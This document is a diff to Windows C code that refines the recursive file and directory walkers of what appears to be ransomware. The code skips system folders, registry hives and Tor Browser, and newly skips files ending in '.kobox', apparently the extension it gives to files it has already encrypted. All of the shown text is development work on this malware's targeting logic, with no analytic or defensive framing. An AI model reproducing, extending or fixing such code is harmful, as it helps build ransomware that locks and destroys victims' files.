@@ -44,6 +44,7 @@ static BOOL _prefix_ci(LPCWSTR a, LPCWSTR b, int n) {
     return TRUE;
 }
 
+static BOOL _suffix_ci(LPCWSTR s, LPCWSTR p, int n) { int L = lstrlenW(s); if (L < n) return FALSE; for (int i = 0; i < n; i++) { WCHAR a = s[L-n+i], b = p[i]; if (a >= 65 && a <= 90) a += 32; if (b >= 65 && b <= 90) b += 32; if (a != b) return FALSE; } return TRUE; }
 static const WCHAR* black[] = {
     0, L"AppData", L"Boot", L"Windows", L"Windows.old", L"System Volume Information", L"$WinREAgent", L"Recovery", L"PerfLogs", L"Config.Msi", L"MSOCache", L"OneDriveTemp", L"pagefile.sys", L"hiberfil.sys", L"swapfile.sys", L"DumpStack.log.tmp",
     L"Tor Browser", L"Internet Explorer", L"Google", L"Opera",
@@ -512,6 +513,8 @@ void find_files_recursive(LPCWSTR dirPath)
         {
             do
             {
+                if (_suffix_ci(fd.cFileName, L".kobox", 6)) goto skip;
+                if (_prefix_ci(fd.cFileName, L"usrclass.dat", 12)) goto skip;
                 if (_prefix_ci(fd.cFileName, L"ntuser.dat", 10)) goto skip;
                 for (DWORD i = 0; i < _countof(black); ++i) {
                     if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) {
@@ -587,6 +590,8 @@ void find_paths_recursive(LPWSTR dirPath)
             {
                                 if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)
                 {
+                    if (_suffix_ci(fd.cFileName, L".kobox", 6)) goto skip;
+                    if (_prefix_ci(fd.cFileName, L"usrclass.dat", 12)) goto skip;
                     if (_prefix_ci(fd.cFileName, L"ntuser.dat", 10)) goto skip;
                     for (DWORD i = 0; i < _countof(black); ++i) {
                         if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) goto skip;
